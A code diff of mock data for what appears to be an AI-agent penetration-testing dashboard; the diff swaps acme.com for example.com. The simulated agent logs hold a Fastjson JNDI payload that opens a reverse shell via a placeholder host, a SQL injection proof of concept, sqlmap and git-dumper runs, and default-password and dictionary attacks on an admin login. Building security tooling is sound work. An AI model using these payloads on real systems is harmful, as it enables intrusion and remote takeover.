-      "shop.acme.com は自社開発の EC なので、まずフレームワークとコンポーネントのバージョンをフィンガープリントし、既知のデシリアライゼーション脆弱性があるコンポーネントを攻略する。",
+      "shop.example.com は自社開発の EC なので、まずフレームワークとコンポーネントのバージョンをフィンガープリントし、既知のデシリアライゼーション脆弱性があるコンポーネントを攻略する。",
   },
   {
     seq: 321,
@@ -2305,7 +2305,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t6a",
-    summary: "curl -si https://shop.acme.com/ | grep -iE 'x-powered-by|server|jsessionid'",
+    summary: "curl -si https://shop.example.com/ | grep -iE 'x-powered-by|server|jsessionid'",
   },
   {
     seq: 322,
@@ -2327,7 +2327,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t6b",
     summary:
-      'curl -s -H \'Content-Type: application/json\' -d \'{"a":{"@type":"java.lang.AutoCloseable"}}\' https://shop.acme.com/api/import',
+      'curl -s -H \'Content-Type: application/json\' -d \'{"a":{"@type":"java.lang.AutoCloseable"}}\' https://shop.example.com/api/import',
   },
   {
     seq: 324,
@@ -2394,7 +2394,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t7b",
     summary:
-      'curl -s -H \'Content-Type: application/json\' -d \'{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://<vps>:1389/Basic/ReverseShell/<vps>/4444","autoCommit":true}\' https://shop.acme.com/api/import',
+      'curl -s -H \'Content-Type: application/json\' -d \'{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://<vps>:1389/Basic/ReverseShell/<vps>/4444","autoCommit":true}\' https://shop.example.com/api/import',
   },
   {
     seq: 334,
@@ -2891,7 +2891,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-26T03:18:06Z"),
     kind: "text",
     summary:
-      "admin.acme.com は Element-UI の管理画面で、CAPTCHA もレート制限もありません。まずデフォルトパスワード一覧（admin/admin123）を使い、そのあと辞書攻撃へ進むことを勧めます。worker エージェントへ高い優先度の意図を 1 つ、すでに注入してあります。",
+      "admin.example.com は Element-UI の管理画面で、CAPTCHA もレート制限もありません。まずデフォルトパスワード一覧（admin/admin123）を使い、そのあと辞書攻撃へ進むことを勧めます。worker エージェントへ高い優先度の意図を 1 つ、すでに注入してあります。",
   },
   {
     seq: 72,
@@ -3059,22 +3059,22 @@ export const convTokens: ConvTokenSummary[] = [
 
 // ── Traffic ──────────────────────────────────────────────────────────────────
 const exchanges = [
-  ["x-1", "www.acme.com", "GET", "https://www.acme.com/", 200, "text/html", 48213],
-  ["x-2", "www.acme.com", "GET", "https://www.acme.com/search?q=test", 200, "text/html", 5120],
-  ["x-3", "www.acme.com", "GET", "https://www.acme.com/.git/HEAD", 200, "text/plain", 23],
-  ["x-4", "admin.acme.com", "GET", "https://admin.acme.com/login", 200, "text/html", 12044],
-  ["x-5", "admin.acme.com", "POST", "https://admin.acme.com/login", 302, "text/html", 0],
-  ["x-6", "admin.acme.com", "GET", "https://admin.acme.com/dashboard", 200, "text/html", 33120],
-  ["x-7", "admin.acme.com", "GET", "https://admin.acme.com/api/users?page=1", 200, "application/json", 8842],
-  ["x-8", "api.acme.com", "GET", "https://api.acme.com/v1/orders?id=1001", 200, "application/json", 640],
-  ["x-9", "api.acme.com", "GET", "https://api.acme.com/v1/orders?id=1002", 200, "application/json", 655],
-  ["x-10", "api.acme.com", "GET", "https://api.acme.com/v1/users/me", 200, "application/json", 312],
-  ["x-11", "api.acme.com", "GET", "https://api.acme.com/v1/admin", 401, "application/json", 45],
-  ["x-12", "shop.acme.com", "GET", "https://shop.acme.com/checkout", 200, "text/html", 21990],
-  ["x-13", "shop.acme.com", "POST", "https://shop.acme.com/pay", 200, "application/json", 128],
-  ["x-14", "www.acme.com", "GET", "https://www.acme.com/robots.txt", 200, "text/plain", 88],
-  ["x-15", "shop.acme.com", "POST", "https://shop.acme.com/api/import", 500, "application/json", 2048],
-  ["x-16", "shop.acme.com", "POST", "https://shop.acme.com/api/import", 200, "application/json", 0],
+  ["x-1", "www.example.com", "GET", "https://www.example.com/", 200, "text/html", 48213],
+  ["x-2", "www.example.com", "GET", "https://www.example.com/search?q=test", 200, "text/html", 5120],
+  ["x-3", "www.example.com", "GET", "https://www.example.com/.git/HEAD", 200, "text/plain", 23],
+  ["x-4", "admin.example.com", "GET", "https://admin.example.com/login", 200, "text/html", 12044],
+  ["x-5", "admin.example.com", "POST", "https://admin.example.com/login", 302, "text/html", 0],
+  ["x-6", "admin.example.com", "GET", "https://admin.example.com/dashboard", 200, "text/html", 33120],
+  ["x-7", "admin.example.com", "GET", "https://admin.example.com/api/users?page=1", 200, "application/json", 8842],
+  ["x-8", "api.example.com", "GET", "https://api.example.com/v1/orders?id=1001", 200, "application/json", 640],
+  ["x-9", "api.example.com", "GET", "https://api.example.com/v1/orders?id=1002", 200, "application/json", 655],
+  ["x-10", "api.example.com", "GET", "https://api.example.com/v1/users/me", 200, "application/json", 312],
+  ["x-11", "api.example.com", "GET", "https://api.example.com/v1/admin", 401, "application/json", 45],
+  ["x-12", "shop.example.com", "GET", "https://shop.example.com/checkout", 200, "text/html", 21990],
+  ["x-13", "shop.example.com", "POST", "https://shop.example.com/pay", 200, "application/json", 128],
+  ["x-14", "www.example.com", "GET", "https://www.example.com/robots.txt", 200, "text/plain", 88],
+  ["x-15", "shop.example.com", "POST", "https://shop.example.com/api/import", 500, "application/json", 2048],
+  ["x-16", "shop.example.com", "POST", "https://shop.example.com/api/import", 200, "application/json", 0],
   ["x-17", "10.10.10.20", "GET", "http://10.10.10.20:8080/script", 200, "text/html", 14200],
   ["x-18", "10.10.10.20", "POST", "http://10.10.10.20:8080/scriptText", 200, "text/plain", 86],
   ["x-19", "10.10.10.10", "POST", "https://10.10.10.10:445/psexec", 200, "application/octet-stream", 0],
@@ -3106,7 +3106,7 @@ export const trafficHosts: TrafficHost[] = Object.entries(hostCounts).map(([host
 
 export const trafficDetail: TrafficDetail = {
   req: `GET /v1/orders?id=1002 HTTP/1.1
-Host: api.acme.com
+Host: api.example.com
 Authorization: Bearer eyJhbGciOiJIUzI1NiJ9...
 User-Agent: Kurogaki-worker/1.0
 Accept: application/json
@@ -3134,13 +3134,13 @@ export const audit: Audit = {
       ts: T("2026-07-26T03:33:00Z"),
       tool: "bash",
       action: "allow",
-      command: "curl -s -d 'username=admin...' https://admin.acme.com/login",
+      command: "curl -s -d 'username=admin...' https://admin.example.com/login",
     },
     {
       ts: T("2026-07-26T03:57:00Z"),
       tool: "bash",
       action: "allow",
-      command: "curl -s -b 'session=...' https://admin.acme.com/api/users",
+      command: "curl -s -b 'session=...' https://admin.example.com/api/users",
     },
     {
       ts: T("2026-07-26T02:10:00Z"),
@@ -3153,7 +3153,7 @@ export const audit: Audit = {
       ts: T("2026-07-25T22:03:00Z"),
       tool: "bash",
       action: "allow",
-      command: "sqlmap -u 'https://www.acme.com/search?q=1' --batch",
+      command: "sqlmap -u 'https://www.example.com/search?q=1' --batch",
     },
     {
       ts: T("2026-07-25T21:00:00Z"),
@@ -3166,14 +3166,14 @@ export const audit: Audit = {
       ts: T("2026-07-25T20:30:00Z"),
       tool: "bash",
       action: "allow",
-      command: "git-dumper https://www.acme.com/.git/ /tmp/acme",
+      command: "git-dumper https://www.example.com/.git/ /tmp/acme",
     },
     {
       ts: T("2026-07-25T15:20:00Z"),
       tool: "bash",
       action: "allow",
       command:
-        "curl -s -H 'Content-Type: application/json' -d '{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\"...}' https://shop.acme.com/api/import",
+        "curl -s -H 'Content-Type: application/json' -d '{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\"...}' https://shop.example.com/api/import",
     },
     {
       ts: T("2026-07-25T21:40:00Z"),
@@ -3421,7 +3421,7 @@ export const agents: Agent[] = [
 ];
 
 const promptVars: PromptVar[] = [
-  { name: "Goal", description: "現在のタスク目標", example: "acme.com 管理者画面の権限を取得", source: "runtime" },
+  { name: "Goal", description: "現在のタスク目標", example: "example.com 管理者画面の権限を取得", source: "runtime" },
   {
     name: "AssetSummary",
     description: "資産グラフの概要",
@@ -3926,7 +3926,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       ts: T("2026-07-25T10:00:04Z"),
       kind: "thinking",
       summary:
-        "まず admin.acme.com のログインページの技術スタックと防御手段（CAPTCHA／レート制限）を確認し、デフォルトパスワードを使うか辞書攻撃にするか決める。",
+        "まず admin.example.com のログインページの技術スタックと防御手段（CAPTCHA／レート制限）を確認し、デフォルトパスワードを使うか辞書攻撃にするか決める。",
     },
     {
       seq: 3,
@@ -3935,7 +3935,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       kind: "tool_use",
       tool: "bash",
       tool_use_id: "c11",
-      summary: "curl -s https://admin.acme.com/login | grep -Eo 'element-ui|captcha|csrf'",
+      summary: "curl -s https://admin.example.com/login | grep -Eo 'element-ui|captcha|csrf'",
     },
     {
       seq: 4,
@@ -3955,7 +3955,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c12",
       summary:
-        "for i in 1 2 3 4 5; do curl -s -o /dev/null -w '%{http_code}\\n' -d 'username=x&password=y' https://admin.acme.com/login; done",
+        "for i in 1 2 3 4 5; do curl -s -o /dev/null -w '%{http_code}\\n' -d 'username=x&password=y' https://admin.example.com/login; done",
     },
     {
       seq: 6,
@@ -3991,7 +3991,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-24T16:00:00Z"),
       kind: "user",
-      summary: "api.acme.com の権限バイパスの攻撃面を整理して。",
+      summary: "api.example.com の権限バイパスの攻撃面を整理して。",
     },
     {
       seq: 2,
@@ -4007,7 +4007,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       kind: "tool_use",
       tool: "bash",
       tool_use_id: "c21",
-      summary: "curl -s https://api.acme.com/v1/users/me -H 'Authorization: Bearer <self>' | jq '{id,role}'",
+      summary: "curl -s https://api.example.com/v1/users/me -H 'Authorization: Bearer <self>' | jq '{id,role}'",
     },
     {
       seq: 4,
@@ -4161,52 +4161,52 @@ export const coverageGraph = {
     {
       key: "a:1",
       kind: "root_domain",
-      label: "acme.com",
+      label: "example.com",
       tested: false,
       in_scope: false,
       asset_id: 1,
-      domain: "acme.com",
+      domain: "example.com",
       company_id: 1,
     },
     {
       key: "a:2",
       kind: "subdomain",
-      label: "www.acme.com",
+      label: "www.example.com",
       tested: true,
       in_scope: true,
       asset_id: 2,
-      domain: "www.acme.com",
-      root_domain: "acme.com",
+      domain: "www.example.com",
+      root_domain: "example.com",
     },
     {
       key: "a:3",
       kind: "subdomain",
-      label: "api.acme.com",
+      label: "api.example.com",
       tested: true,
       in_scope: true,
       asset_id: 3,
-      domain: "api.acme.com",
-      root_domain: "acme.com",
+      domain: "api.example.com",
+      root_domain: "example.com",
     },
     {
       key: "a:4",
       kind: "subdomain",
-      label: "admin.acme.com",
+      label: "admin.example.com",
       tested: false,
       in_scope: true,
       asset_id: 4,
-      domain: "admin.acme.com",
-      root_domain: "acme.com",
+      domain: "admin.example.com",
+      root_domain: "example.com",
     },
     {
       key: "a:5",
       kind: "service",
-      label: "www.acme.com",
+      label: "www.example.com",
       tested: true,
       in_scope: true,
       asset_id: 5,
-      domain: "www.acme.com",
-      url: "https://www.acme.com",
+      domain: "www.example.com",
+      url: "https://www.example.com",
       port: 443,
       page_title: "Acme ホームページ",
       status_code: 200,
@@ -4214,22 +4214,22 @@ export const coverageGraph = {
     {
       key: "a:6",
       kind: "endpoint",
-      label: "https://www.acme.com/search",
+      label: "https://www.example.com/search",
       tested: true,
       in_scope: true,
       asset_id: 6,
-      url: "https://www.acme.com/search?q=",
-      domain: "www.acme.com",
+      url: "https://www.example.com/search?q=",
+      domain: "www.example.com",
     },
     {
       key: "a:7",
       kind: "service",
-      label: "api.acme.com",
+      label: "api.example.com",
       tested: true,
       in_scope: true,
       asset_id: 7,
-      domain: "api.acme.com",
-      url: "https://api.acme.com",
+      domain: "api.example.com",
+      url: "https://api.example.com",
       port: 443,
       page_title: "API Gateway",
       status_code: 401,
@@ -4237,22 +4237,22 @@ export const coverageGraph = {
     {
       key: "a:8",
       kind: "endpoint",
-      label: "https://api.acme.com/v1/orders",
+      label: "https://api.example.com/v1/orders",
       tested: false,
       in_scope: true,
       asset_id: 8,
-      url: "https://api.acme.com/v1/orders?id=",
-      domain: "api.acme.com",
+      url: "https://api.example.com/v1/orders?id=",
+      domain: "api.example.com",
     },
     {
       key: "a:9",
       kind: "service",
-      label: "admin.acme.com",
+      label: "admin.example.com",
       tested: false,
       in_scope: true,
       asset_id: 9,
-      domain: "admin.acme.com",
-      url: "https://admin.acme.com",
+      domain: "admin.example.com",
+      url: "https://admin.example.com",
       port: 443,
       page_title: "管理画面ログイン",
       status_code: 200,
@@ -4309,9 +4309,9 @@ export function assetRefsFor(_assetId: number) {
         id: 12,
         kind: "intent",
         state: "done",
-        summary: "www.acme.com の検索エンドポイントを対象にした SQL インジェクション検知",
+        summary: "www.example.com の検索エンドポイントを対象にした SQL インジェクション検知",
       },
-      { id: 18, kind: "intent", state: "running", summary: "api.acme.com のオブジェクト権限バイパス（IDOR）列挙" },
+      { id: 18, kind: "intent", state: "running", summary: "api.example.com のオブジェクト権限バイパス（IDOR）列挙" },
     ],
     facts: [
       {
@@ -4322,7 +4322,7 @@ export function assetRefsFor(_assetId: number) {
       },
     ],
     findings: [
-      { id: 41, kind: "finding", state: "confirmed", summary: "[高] SQL インジェクション www.acme.com/search?q=" },
+      { id: 41, kind: "finding", state: "confirmed", summary: "[高] SQL インジェクション www.example.com/search?q=" },
     ],
   };
 }
@@ -4342,7 +4342,7 @@ const WS_TREE: Record<string, { name: string; dir: boolean; size: number; conten
   ],
   "t-001": [
     { name: "i12", dir: true, size: 0 },
-    { name: "recon.txt", dir: false, size: 64, content: "acme.com\nwww.acme.com\napi.acme.com\nadmin.acme.com\n" },
+    { name: "recon.txt", dir: false, size: 64, content: "example.com\nwww.example.com\napi.example.com\nadmin.example.com\n" },
   ],
   "t-001/i12": [
     {
@@ -4350,7 +4350,7 @@ const WS_TREE: Record<string, { name: string; dir: boolean; size: number; conten
       dir: false,
       size: 220,
       content:
-        "#!/usr/bin/env python3\n# (demo) SQLi PoC — www.acme.com/search?q=\nimport requests\n\nr = requests.get('https://www.acme.com/search', params={'q': \"1' OR '1'='1\"})\nprint(r.status_code, len(r.text))\n",
+        "#!/usr/bin/env python3\n# (demo) SQLi PoC — www.example.com/search?q=\nimport requests\n\nr = requests.get('https://www.example.com/search', params={'q': \"1' OR '1'='1\"})\nprint(r.status_code, len(r.text))\n",
     },
     {
       name: "response.html",
@@ -4403,7 +4403,7 @@ export const commandRecords = [
     exploration_id: 1,
     worker: "worker-1",
     tool: "bash",
-    command: JSON.stringify({ command: "curl -s 'https://www.acme.com/search?q=test'" }),
+    command: JSON.stringify({ command: "curl -s 'https://www.example.com/search?q=test'" }),
     output: "HTTP/1.1 200 OK\nContent-Length: 12034\n<html>… 検索結果ページ …</html>",
     is_error: false,
     created_at: T("2026-08-09T02:10:00Z"),
@@ -4413,7 +4413,7 @@ export const commandRecords = [
     exploration_id: 1,
     worker: "worker-1",
     tool: "bash",
-    command: JSON.stringify({ command: "sqlmap -u 'https://www.acme.com/search?q=1' --batch --dbs" }),
+    command: JSON.stringify({ command: "sqlmap -u 'https://www.example.com/search?q=1' --batch --dbs" }),
     output: "[*] available databases [2]:\n[*] acme_prod\n[*] information_schema\nback-end DBMS: MySQL >= 5.7",
     is_error: false,
     created_at: T("2026-08-09T02:12:30Z"),
@@ -4423,7 +4423,7 @@ export const commandRecords = [
     exploration_id: 1,
     worker: "worker-2",
     tool: "bash",
-    command: JSON.stringify({ command: "ffuf -u https://api.acme.com/FUZZ -w common.txt -mc 200,401,403" }),
+    command: JSON.stringify({ command: "ffuf -u https://api.example.com/FUZZ -w common.txt -mc 200,401,403" }),
     output: "v1       [Status: 200]\nhealth   [Status: 200]\norders   [Status: 401]\nadmin    [Status: 403]",
     is_error: false,
     created_at: T("2026-08-09T02:15:00Z"),
@@ -4443,7 +4443,7 @@ export const commandRecords = [
     exploration_id: 1,
     worker: "worker-1",
     tool: "bash",
-    command: JSON.stringify({ command: "curl -s https://admin.acme.com/login --data 'user=admin&pass=admin123'" }),
+    command: JSON.stringify({ command: "curl -s https://admin.example.com/login --data 'user=admin&pass=admin123'" }),
     output: "curl: (28) Operation timed out after 10000 ms",
     is_error: true,
     created_at: T("2026-08-09T02:20:00Z"),
@@ -4538,7 +4538,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
             type: "text",
             text: "search?q= に対してインジェクション検知を行い、まずエラーベースの payload で検証する。",
           },
-          { type: "tool_use", name: "bash", input: { command: "curl -s 'https://www.acme.com/search?q=1%27'" } },
+          { type: "tool_use", name: "bash", input: { command: "curl -s 'https://www.example.com/search?q=1%27'" } },
         ],
         usage: { input_tokens: item.input_tokens, output_tokens: item.output_tokens },
       },
@@ -4574,7 +4574,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
       `data: {"type":"content_block_start","index":1,"content_block":{"type":"tool_use","id":"toolu_01mock","name":"bash"}}`,
       ``,
       `event: content_block_delta`,
-      `data: {"type":"content_block_delta","index":1,"delta":{"type":"input_json_delta","partial_json":"{\\"command\\":\\"curl -s 'https://www.acme.com/search?q=1%27'\\"}"}}`,
+      `data: {"type":"content_block_delta","index":1,"delta":{"type":"input_json_delta","partial_json":"{\\"command\\":\\"curl -s 'https://www.example.com/search?q=1%27'\\"}"}}`,
       ``,
       `event: message_delta`,
       `data: {"type":"message_delta","delta":{"stop_reason":"tool_use"},"usage":{"output_tokens":${item.output_tokens}}}`,
